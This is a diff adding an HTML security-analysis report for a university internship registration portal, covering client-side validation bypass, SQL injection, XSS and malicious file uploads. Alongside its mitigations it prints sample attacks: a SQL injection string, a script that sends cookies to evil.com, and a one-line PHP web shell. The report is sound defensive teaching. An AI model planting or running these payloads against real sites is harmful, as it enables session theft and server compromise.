@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Part D – Security Analysis</title>
+    <style>
+        body { font-family: 'Segoe UI', sans-serif; max-width: 860px; margin: 40px auto; padding: 0 20px; color: #222; line-height: 1.7; }
+        h1 { color: #1565c0; border-bottom: 3px solid #1565c0; padding-bottom: 8px; }
+        h2 { color: #1a237e; margin-top: 36px; }
+        h3 { color: #0d47a1; margin-top: 20px; }
+        .card { background: #f5f7ff; border-left: 4px solid #1565c0; border-radius: 0 8px 8px 0; padding: 14px 18px; margin: 14px 0; }
+        .danger { background: #fdecea; border-color: #e53935; }
+        .safe   { background: #e8f5e9; border-color: #43a047; }
+        code { background: #eeeeee; padding: 2px 6px; border-radius: 4px; font-family: 'Courier New', monospace; }
+        table { border-collapse: collapse; width: 100%; margin-top: 10px; }
+        th, td { border: 1px solid #ccc; padding: 9px 12px; text-align: left; font-size: .92rem; }
+        th { background: #1565c0; color: #fff; }
+        tr:nth-child(even) { background: #f5f5f5; }
+    </style>
+</head>
+<body>
+
+<h1>🔐 Part D – Security Testing & Analysis</h1>
+<p>This document answers the four security questions required for the University Internship Registration Portal.</p>
+
+<!-- ====================================================== -->
+<h2>Q1 – What Happens if JavaScript is Disabled?</h2>
+
+<div class="card danger">
+    <strong>Risk:</strong> Attackers can disable JavaScript in the browser, bypassing all client-side validation entirely.
+</div>
+
+<h3>What an attacker could attempt:</h3>
+<ul>
+    <li>Submit a form with an empty Student ID, invalid CNIC, or malformed email.</li>
+    <li>Upload a file with a <code>.php</code> extension renamed to avoid the JS file-type check.</li>
+    <li>Skip the AJAX email check and submit duplicate registrations directly.</li>
+</ul>
+
+<h3>How the portal handles this:</h3>
+<div class="card safe">
+    <p>The form uses <code>novalidate</code> on the HTML element deliberately — <em>all</em> real security lives in <strong>register.php</strong>.
+    Every field is re-validated with PHP regex, PHP <code>filter_var()</code>, and MySQL constraints.
+    The JS validation is purely a <strong>UX convenience layer</strong>, never a security gate.</p>
+</div>
+
+<table>
+    <tr><th>Field</th><th>PHP check</th><th>DB check</th></tr>
+    <tr><td>Student ID</td><td><code>preg_match('^[A-Z]{2}\d{2}-[A-Z]{2,3}-\d{3}$')</code></td><td>CHECK constraint + UNIQUE</td></tr>
+    <tr><td>Email</td><td><code>filter_var(FILTER_VALIDATE_EMAIL)</code></td><td>UNIQUE key</td></tr>
+    <tr><td>Password</td><td>length + regex checks</td><td>stored as bcrypt hash</td></tr>
+    <tr><td>CGPA</td><td>is_numeric + range check</td><td>CHECK (cgpa BETWEEN 0 AND 4)</td></tr>
+    <tr><td>Resume</td><td>finfo MIME + magic bytes</td><td>path stored, not executed</td></tr>
+</table>
+
+<!-- ====================================================== -->
+<h2>Q2 – How is SQL Injection Prevented?</h2>
+
+<div class="card danger">
+    <strong>Attack example:</strong> Attacker enters email:<br>
+    <code>' OR '1'='1</code> — in an unsafe query this would return all rows.
+</div>
+
+<h3>Vulnerable (bad) code:</h3>
+<pre style="background:#272822;color:#f8f8f2;padding:14px;border-radius:8px;overflow:auto;font-size:.88rem;">
+// ❌ NEVER do this:
+$sql = "SELECT * FROM students WHERE email = '" . $_POST['email'] . "'";
+$result = $db->query($sql);
+</pre>
+
+<h3>Our secure approach – Prepared Statements:</h3>
+<pre style="background:#1b2631;color:#aed6f1;padding:14px;border-radius:8px;overflow:auto;font-size:.88rem;">
+// ✅ What we use in check_email.php and register.php:
+$stmt = $db->prepare('SELECT id FROM students WHERE email = ? LIMIT 1');
+$stmt->bind_param('s', $email);   // 's' = string type
+$stmt->execute();
+</pre>
+
+<div class="card safe">
+    <strong>Why this is safe:</strong> The <code>?</code> placeholder is sent to MySQL separately from the SQL text.
+    MySQL's engine parses the query <em>before</em> any user data arrives, so the data can never change
+    the query's structure. Even if an attacker enters <code>' OR 1=1 --</code>, MySQL treats it as
+    a literal string to search for, not as SQL commands.
+</div>
+
+<h3>Additional layers:</h3>
+<ul>
+    <li>Input trimming and regex filtering before even hitting the DB.</li>
+    <li><code>mysqli_report(MYSQLI_REPORT_ERROR | MYSQLI_REPORT_STRICT)</code> — throws exceptions rather than silently failing.</li>
+    <li>Principle of least privilege: DB user should only have INSERT/SELECT on this one table.</li>
+</ul>
+
+<!-- ====================================================== -->
+<h2>Q3 – How is XSS (Cross-Site Scripting) Prevented?</h2>
+
+<div class="card danger">
+    <strong>Attack example:</strong> Attacker types in the name field:<br>
+    <code>&lt;script&gt;document.location='http://evil.com?c='+document.cookie&lt;/script&gt;</code><br>
+    If stored and echoed raw, it runs in every visitor's browser.
+</div>
+
+<h3>Prevention strategies used in the portal:</h3>
+
+<table>
+    <tr><th>Technique</th><th>Where applied</th><th>How</th></tr>
+    <tr>
+        <td>Output encoding</td>
+        <td>All PHP echo statements</td>
+        <td><code>htmlspecialchars($val, ENT_QUOTES | ENT_HTML5, 'UTF-8')</code> — converts <code>&lt;</code> to <code>&amp;lt;</code></td>
+    </tr>
+    <tr>
+        <td>Content-Type header</td>
+        <td>AJAX endpoint</td>
+        <td><code>header('Content-Type: application/json')</code> prevents browser from sniffing HTML</td>
+    </tr>
+    <tr>
+        <td>X-Content-Type-Options</td>
+        <td>AJAX endpoint</td>
+        <td><code>nosniff</code> header prevents MIME confusion attacks</td>
+    </tr>
+    <tr>
+        <td>Whitelist validation</td>
+        <td>Department field</td>
+        <td>Only pre-approved values accepted via PHP <code>in_array()</code></td>
+    </tr>
+    <tr>
+        <td>No raw echo</td>
+        <td>Entire codebase</td>
+        <td>Every user-supplied value is wrapped in <code>xss()</code> helper before output</td>
+    </tr>
+</table>
+
+<pre style="background:#1b2631;color:#aed6f1;padding:14px;border-radius:8px;overflow:auto;font-size:.88rem;">
+// Our xss() helper function in register.php:
+function xss(string $val): string {
+    return htmlspecialchars($val, ENT_QUOTES | ENT_HTML5, 'UTF-8');
+}
+
+// Safe output:
+echo xss($_POST['full_name']);  // &lt;script&gt; becomes harmless text
+</pre>
+
+<!-- ====================================================== -->
+<h2>Q4 – What Happens if Someone Uploads a .php File Renamed as .pdf?</h2>
+
+<div class="card danger">
+    <strong>Attack scenario:</strong><br>
+    Attacker creates <code>shell.php</code> containing:<br>
+    <code>&lt;?php system($_GET['cmd']); ?&gt;</code><br>
+    Renames it to <code>shell.pdf</code> and uploads it.<br>
+    If the server saves it as-is and it ends up in a web-accessible folder,
+    visiting <code>/uploads/shell.pdf?cmd=whoami</code> executes server commands.
+</div>
+
+<h3>How our portal stops this attack – 4 layers:</h3>
+
+<table>
+    <tr><th>#</th><th>Check</th><th>Code</th><th>What it catches</th></tr>
+    <tr>
+        <td>1</td>
+        <td>Extension check</td>
+        <td><code>pathinfo($name, PATHINFO_EXTENSION) === 'pdf'</code></td>
+        <td>Rejects <code>shell.php</code>, <code>shell.php.pdf</code> (checks last extension)</td>
+    </tr>
+    <tr>
+        <td>2</td>
+        <td>MIME via finfo</td>
+        <td><code>finfo::file($tmpPath)</code> → must equal <code>application/pdf</code></td>
+        <td>Reads actual file bytes, not the HTTP header which attackers control</td>
+    </tr>
+    <tr>
+        <td>3</td>
+        <td>PDF magic number</td>
+        <td>First 4 bytes must be <code>%PDF</code></td>
+        <td>Catches PHP code disguised as PDF even if MIME is spoofed</td>
+    </tr>
+    <tr>
+        <td>4</td>
+        <td>Randomised filename</td>
+        <td><code>uniqid() . '.pdf'</code> — attacker cannot predict the saved name</td>
+        <td>Even if somehow saved, attacker cannot guess the URL to execute it</td>
+    </tr>
+</table>
+
+<h3>Additionally recommended for production:</h3>
+<div class="card safe">
+<ul>
+    <li>Store uploads <strong>outside the web root</strong> (e.g., <code>C:/wamp64/private_uploads/</code>) and serve via a PHP download script — PHP files there are never executed by Apache.</li>
+    <li>Add an <code>.htaccess</code> in the uploads folder: <code>php_flag engine off</code> — disables PHP execution.</li>
+    <li>Scan with ClamAV or VirusTotal API for malware.</li>
+    <li>Set strict file permissions (read-only for the web process).</li>
+</ul>
+</div>
+
+<h3>Upload folder .htaccess (include this file):</h3>
+<pre style="background:#272822;color:#f8f8f2;padding:14px;border-radius:8px;font-size:.88rem;">
+# /uploads/.htaccess
+php_flag engine off
+Options -ExecCGI
+AddHandler cgi-script .php .pl .py .sh
+</pre>
+
+<hr style="margin-top:40px">
+<p style="color:#888;font-size:.85rem;">University Internship Registration Portal — Security Analysis Report</p>
+</body>
+</html>
